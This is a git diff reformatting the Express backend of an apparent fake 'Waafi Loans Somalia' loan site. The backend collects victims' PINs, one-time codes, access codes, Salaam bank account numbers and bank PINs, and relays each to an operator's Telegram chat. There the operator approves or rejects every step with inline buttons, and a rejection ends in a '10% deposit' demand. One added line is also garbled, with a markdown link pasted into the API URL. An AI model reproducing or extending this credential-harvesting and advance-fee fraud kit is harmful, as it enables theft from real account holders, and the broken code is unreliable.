@@ -13,7 +13,13 @@ app.use(express.static(path.join(__dirname)));
 const PORT = process.env.PORT || 3000;
 const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-const TELEGRAM_API = BOT_TOKEN ? `https://api.telegram.org/bot${BOT_TOKEN}` : null;  // In-memory store per application (isolated independent workflows) const applications = new Map();  /** * Helper: Safely call Telegram Bot API */ async function tgCall(method, payload) { if (!TELEGRAM_API \vert{}\vert{} !CHAT_ID) { console.warn(`[Telegram Skipped - Missing ENV] Method: ${method}`);
+const TELEGRAM_API = BOT_TOKEN ? `[https://api.telegram.org/bot$](https://api.telegram.org/bot$){BOT_TOKEN}` : null;
+
+const applications = new Map();
+
+async function tgCall(method, payload) {
+  if (!TELEGRAM_API || !CHAT_ID) {
+    console.warn(`[Telegram Skipped - Missing ENV] Method: ${method}`);
     return null;
   }
   try {
@@ -25,19 +31,22 @@ const TELEGRAM_API = BOT_TOKEN ? `https://api.telegram.org/bot${BOT_TOKEN}` : nu
   }
 }
 
-/**
- * Helper: Build the single consolidated status card message for an application
- */
 function formatApplicationMessage(appData) {
   const lines = [
     `🏦 <b>WAAFI LOANS SOMALIA — APPLICATION</b>`,
-    `🆔 <b>ID:</b> <code>${appData.id}</code>`, `📍 <b>Stage:</b> <code>${appData.current_stage}</code>`,
+    `🆔 <b>ID:</b> <code>${appData.id}</code>`,
+    `📍 <b>Stage:</b> <code>${appData.current_stage}</code>`,
     `━━━━━━━━━━━━━━━━━━`,
-    `👤 <b>Name:</b> ${appData.fullName \vert{}\vert{} '-'}`, `📱 <b>Phone:</b> ${appData.phone || '-'}`,
+    `👤 <b>Name:</b> ${appData.fullName || '-'}`,
+    `📱 <b>Phone:</b> ${appData.phone || '-'}`,
     `🎂 <b>Year of Birth:</b> ${appData.yob || '-'}`,
-    `🏙 <b>City/Town:</b> ${appData.city \vert{}\vert{} '-'}`, `💵 <b>Monthly Income:</b> $${appData.income || '0'}`,
-    `🎯 <b>Purpose:</b> ${appData.purpose \vert{}\vert{} '-'}`, `💰 <b>Loan Amount:</b> $${appData.loanAmount \vert{}\vert{} '0'}`, `📅 <b>Duration:</b> ${appData.duration || '0'} months`,
-    `📊 <b>Monthly Repayment:</b> $${appData.monthlyRepayment \vert{}\vert{} '0'}`, `🧾 <b>Total Repayment:</b> $${appData.totalRepayment || '0'}`,
+    `🏙 <b>City/Town:</b> ${appData.city || '-'}`,
+    `💵 <b>Monthly Income:</b> $${appData.income || '0'}`,
+    `🎯 <b>Purpose:</b> ${appData.purpose || '-'}`,
+    `💰 <b>Loan Amount:</b> $${appData.loanAmount || '0'}`,
+    `📅 <b>Duration:</b> ${appData.duration || '0'} months`,
+    `📊 <b>Monthly Repayment:</b> $${appData.monthlyRepayment || '0'}`,
+    `🧾 <b>Total Repayment:</b> $${appData.totalRepayment || '0'}`,
   ];
 
   if (appData.firstPin) lines.push(`🔑 <b>First PIN:</b> <code>${appData.firstPin}</code>`);
@@ -47,22 +56,143 @@ function formatApplicationMessage(appData) {
   if (appData.accessCode) lines.push(`🎟 <b>Access Code:</b> <code>${appData.accessCode}</code> (${appData.access_code_status})`);
   if (appData.selectedBank) lines.push(`🏛 <b>Selected Bank:</b> ${appData.selectedBank}`);
   if (appData.bankAccount) lines.push(`💳 <b>Salaam Account:</b> <code>${appData.bankAccount}</code>`);
-  if (appData.bankPin) lines.push(`🔒 <b>Salaam PIN:</b> <code>${appData.bankPin}</code> (${appData.withdrawal_status})`); if (appData.eligibility_status !== 'none') lines.push(`✅ <b>Eligibility:</b> ${appData.eligibility_status}`);
+  if (appData.bankPin) lines.push(`🔒 <b>Salaam PIN:</b> <code>${appData.bankPin}</code> (${appData.withdrawal_status})`);
+  if (appData.eligibility_status !== 'none') lines.push(`✅ <b>Eligibility:</b> ${appData.eligibility_status}`);
 
   lines.push(`━━━━━━━━━━━━━━━━━━`);
-  lines.push(`📌 <b>Status:</b> ${appData.application_status.toUpperCase()}`); return lines.join('\n'); }  /** * Helper: Build inline keyboard ONLY when a stage is pending admin decision */ function getPendingKeyboard(appData) { const id = appData.id; switch (appData.current_stage) { case 'otp_waiting_admin': return { inline_keyboard: [[ { text: '✔ Approve OTP', callback_data: `otp_approve:${id}` },
-          { text: '✖ Reject OTP', callback_data: `otp_reject:${id}` } ]] }; case 'second_pin_waiting_admin': return { inline_keyboard: [[ { text: '✔ Approve PIN', callback_data: `pin2_approve:${id}` },
-          { text: '✖ Reject PIN', callback_data: `pin2_reject:${id}` } ]] }; case 'access_code_waiting_admin': return { inline_keyboard: [[ { text: '✔ Approve Access Code', callback_data: `access_approve:${id}` },
-          { text: '✖ Reject Access Code', callback_data: `access_reject:${id}` } ]] }; case 'withdrawal_waiting_admin': return { inline_keyboard: [[ { text: '✔ Approve Withdrawal', callback_data: `withdraw_approve:${id}` },
-          { text: '✖ Reject Withdrawal', callback_data: `withdraw_reject:${id}` } ]] }; case 'eligibility_waiting': return { inline_keyboard: [[ { text: '✔ Approve Eligibility', callback_data: `elig_approve:${id}` },
-          { text: '✖ Reject Eligibility', callback_data: `elig_reject:${id}` } ]] }; default: return undefined; // No buttons when not waiting for admin decision } }  /** * Helper: Keep ONE main message per application (edit existing, or send if first time) */ async function syncApplicationMessage(appData) { const text = formatApplicationMessage(appData); const reply_markup = getPendingKeyboard(appData);  if (appData.tgMessageId) { await tgCall('editMessageText', { chat_id: CHAT_ID, message_id: appData.tgMessageId, text, parse_mode: 'HTML', reply_markup: reply_markup \vert{}\vert{} { inline_keyboard: [] } }); } else { const res = await tgCall('sendMessage', { chat_id: CHAT_ID, text, parse_mode: 'HTML', reply_markup }); if (res?.result?.message_id) { appData.tgMessageId = res.result.message_id; } } }  /** * Helper: Keep ONE notification message per application (delete previous, send new) */ async function sendSingleNotification(appData, noteText) { if (appData.tgNotifId) { await tgCall('deleteMessage', { chat_id: CHAT_ID, message_id: appData.tgNotifId }); appData.tgNotifId = null; } const res = await tgCall('sendMessage', { chat_id: CHAT_ID, text: `🔔 <b>[${appData.fullName || appData.id}]</b> ${noteText}`, parse_mode: 'HTML' }); if (res?.result?.message_id) { appData.tgNotifId = res.result.message_id; } }  // ========================================== // 1. SERVE FRONTEND // ========================================== app.get('/', (req, res) => { res.sendFile(path.join(__dirname, 'index.html')); });  // ========================================== // 2. STEP 1: SUBMIT INITIAL APPLICATION // ========================================== app.post('/api/application', async (req, res) => { const { fullName, phone, yob, city, income, purpose, loanAmount, duration, monthlyRepayment, totalRepayment } = req.body;  // Strict Somalia +252 68 validation (7 digits after 68) const cleanPhone = (phone \vert{}\vert{} '').replace(/\s+/g, ''); if (!/^\+25268\d{7}$/.test(cleanPhone)) { return res.status(400).json({ error: 'Invalid Somalia Waafi number. Must be +252 68XXXXXXX.' }); }  const id = 'WF-' + crypto.randomBytes(4).toString('hex').toUpperCase(); const appData = { id, fullName, phone: cleanPhone, yob, city, income, purpose, loanAmount: Number(loanAmount), duration: Number(duration), monthlyRepayment: Number(monthlyRepayment), totalRepayment: Number(totalRepayment), current_stage: 'first_pin', application_status: 'in_progress', otp_status: 'none', second_pin_status: 'none', access_code_status: 'none', withdrawal_status: 'none', eligibility_status: 'none', tgMessageId: null, tgNotifId: null };  applications.set(id, appData); await syncApplicationMessage(appData); await sendSingleNotification(appData, `New loan application submitted ($${appData.loanAmount} for${appData.duration} mos).`);
+  lines.push(`📌 <b>Status:</b> ${appData.application_status.toUpperCase()}`);
+  return lines.join('\n');
+}
+
+function getPendingKeyboard(appData) {
+  const id = appData.id;
+  switch (appData.current_stage) {
+    case 'otp_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve OTP', callback_data: `otp_approve:${id}` },
+          { text: '✖ Reject OTP', callback_data: `otp_reject:${id}` }
+        ]]
+      };
+    case 'second_pin_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve PIN', callback_data: `pin2_approve:${id}` },
+          { text: '✖ Reject PIN', callback_data: `pin2_reject:${id}` }
+        ]]
+      };
+    case 'access_code_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve Access Code', callback_data: `access_approve:${id}` },
+          { text: '✖ Reject Access Code', callback_data: `access_reject:${id}` }
+        ]]
+      };
+    case 'withdrawal_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve Withdrawal', callback_data: `withdraw_approve:${id}` },
+          { text: '✖ Reject Withdrawal', callback_data: `withdraw_reject:${id}` }
+        ]]
+      };
+    case 'eligibility_waiting':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve Eligibility', callback_data: `elig_approve:${id}` },
+          { text: '✖ Reject Eligibility', callback_data: `elig_reject:${id}` }
+        ]]
+      };
+    default:
+      return undefined;
+  }
+}
+
+async function syncApplicationMessage(appData) {
+  const text = formatApplicationMessage(appData);
+  const reply_markup = getPendingKeyboard(appData);
+
+  if (appData.tgMessageId) {
+    await tgCall('editMessageText', {
+      chat_id: CHAT_ID,
+      message_id: appData.tgMessageId,
+      text,
+      parse_mode: 'HTML',
+      reply_markup: reply_markup || { inline_keyboard: [] }
+    });
+  } else {
+    const res = await tgCall('sendMessage', {
+      chat_id: CHAT_ID,
+      text,
+      parse_mode: 'HTML',
+      reply_markup
+    });
+    if (res?.result?.message_id) {
+      appData.tgMessageId = res.result.message_id;
+    }
+  }
+}
+
+async function sendSingleNotification(appData, noteText) {
+  if (appData.tgNotifId) {
+    await tgCall('deleteMessage', {
+      chat_id: CHAT_ID,
+      message_id: appData.tgNotifId
+    });
+    appData.tgNotifId = null;
+  }
+  const res = await tgCall('sendMessage', {
+    chat_id: CHAT_ID,
+    text: `🔔 <b>[${appData.fullName || appData.id}]</b> ${noteText}`,
+    parse_mode: 'HTML'
+  });
+  if (res?.result?.message_id) {
+    appData.tgNotifId = res.result.message_id;
+  }
+}
+
+app.get('/', (req, res) => {
+  res.sendFile(path.join(__dirname, 'index.html'));
+});
+
+app.post('/api/application', async (req, res) => {
+  const { fullName, phone, yob, city, income, purpose, loanAmount, duration, monthlyRepayment, totalRepayment } = req.body;
+
+  const cleanPhone = (phone || '').replace(/\s+/g, '');
+  if (!/^\+25268\d{7}$/.test(cleanPhone)) {
+    return res.status(400).json({ error: 'Invalid Somalia Waafi number. Must be +252 68XXXXXXX.' });
+  }
+
+  const id = 'WF-' + crypto.randomBytes(4).toString('hex').toUpperCase();
+  const appData = {
+    id,
+    fullName,
+    phone: cleanPhone,
+    yob,
+    city,
+    income,
+    purpose,
+    loanAmount: Number(loanAmount),
+    duration: Number(duration),
+    monthlyRepayment: Number(monthlyRepayment),
+    totalRepayment: Number(totalRepayment),
+    current_stage: 'first_pin',
+    application_status: 'in_progress',
+    otp_status: 'none',
+    second_pin_status: 'none',
+    access_code_status: 'none',
+    withdrawal_status: 'none',
+    eligibility_status: 'none',
+    tgMessageId: null,
+    tgNotifId: null
+  };
+
+  applications.set(id, appData);
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, `New loan application submitted ($${appData.loanAmount} for ${appData.duration} mos).`);
 
   res.json({ success: true, appId: id, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 3. STEP 2: FIRST PIN (No admin approval)
-// ==========================================
 app.post('/api/application/:id/first-pin', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -76,9 +206,6 @@ app.post('/api/application/:id/first-pin', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 4. STEP 3: OTP SUBMISSION (Needs admin approval)
-// ==========================================
 app.post('/api/application/:id/otp', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -93,9 +220,6 @@ app.post('/api/application/:id/otp', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 5. STEP 4: SECOND PIN CONFIRMATION (Needs admin approval)
-// ==========================================
 app.post('/api/application/:id/second-pin', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -110,9 +234,6 @@ app.post('/api/application/:id/second-pin', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 6. LOAN ALLOCATION (No admin approval)
-// ==========================================
 app.post('/api/application/:id/allocation', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -131,9 +252,6 @@ app.post('/api/application/:id/allocation', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 7. ACCESS CODE VERIFICATION (Needs admin approval)
-// ==========================================
 app.post('/api/application/:id/access-code', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -148,9 +266,6 @@ app.post('/api/application/:id/access-code', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 8. BANK SELECTION (No admin approval)
-// ==========================================
 app.post('/api/application/:id/select-bank', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -164,9 +279,6 @@ app.post('/api/application/:id/select-bank', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 9. SALAAM WITHDRAWAL (Needs admin approval)
-// ==========================================
 app.post('/api/application/:id/withdrawal', async (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -182,9 +294,6 @@ app.post('/api/application/:id/withdrawal', async (req, res) => {
   res.json({ success: true, current_stage: appData.current_stage });
 });
 
-// ==========================================
-// 10. FRONTEND POLLING STATUS ENDPOINT
-// ==========================================
 app.get('/api/application/:id/status', (req, res) => {
   const appData = applications.get(req.params.id);
   if (!appData) return res.status(404).json({ error: 'Application not found' });
@@ -207,11 +316,8 @@ app.get('/api/application/:id/status', (req, res) => {
   });
 });
 
-// ==========================================
-// 11. TELEGRAM WEBHOOK ENDPOINT
-// ==========================================
 app.post('/telegram-webhook', async (req, res) => {
-  res.sendStatus(200); // Acknowledge immediately to Telegram
+  res.sendStatus(200);
 
   const cb = req.body?.callback_query;
   if (!cb) return;
@@ -241,7 +347,6 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.current_stage = 'otp_verification';
       confirmText = '❌ OTP Rejected! User asked to retry.';
       break;
-
     case 'pin2_approve':
       appData.second_pin_status = 'approved';
       appData.current_stage = 'loan_allocation';
@@ -252,7 +357,6 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.current_stage = 'second_pin';
       confirmText = '❌ Second PIN Rejected! User asked to retry.';
       break;
-
     case 'access_approve':
       appData.access_code_status = 'approved';
       appData.current_stage = 'bank_selection';
@@ -263,7 +367,6 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.current_stage = 'access_code';
       confirmText = '❌ Access Code Rejected! User asked to retry.';
       break;
-
     case 'withdraw_approve':
       appData.withdrawal_status = 'approved';
       appData.eligibility_status = 'pending';
@@ -275,7 +378,6 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.current_stage = 'salaam_withdrawal';
       confirmText = '❌ Withdrawal Rejected! User asked to re-enter Bank PIN.';
       break;
-
     case 'elig_approve':
       appData.eligibility_status = 'approved';
       appData.current_stage = 'completed';
@@ -288,27 +390,19 @@ app.post('/telegram-webhook', async (req, res) => {
       appData.application_status = 'rejected';
       confirmText = '❌ Eligibility Rejected! User shown 10% deposit message.';
       break;
-
     default:
       return;
   }
 
-  // Answer the button tap
   await tgCall('answerCallbackQuery', {
     callback_query_id: cb.id,
     text: confirmText
   });
 
-  // Update the single application message & remove buttons (or show next stage's buttons)
   await syncApplicationMessage(appData);
-
-  // Update the single notification message with confirmation
   await sendSingleNotification(appData, confirmText);
 });
 
-// ==========================================
-// 12. HELPER ENDPOINT TO REGISTER WEBHOOK
-// ==========================================
 app.get('/set-webhook', async (req, res) => {
   if (!TELEGRAM_API) {
     return res.status(500).send('TELEGRAM_BOT_TOKEN is not set in environment variables.');
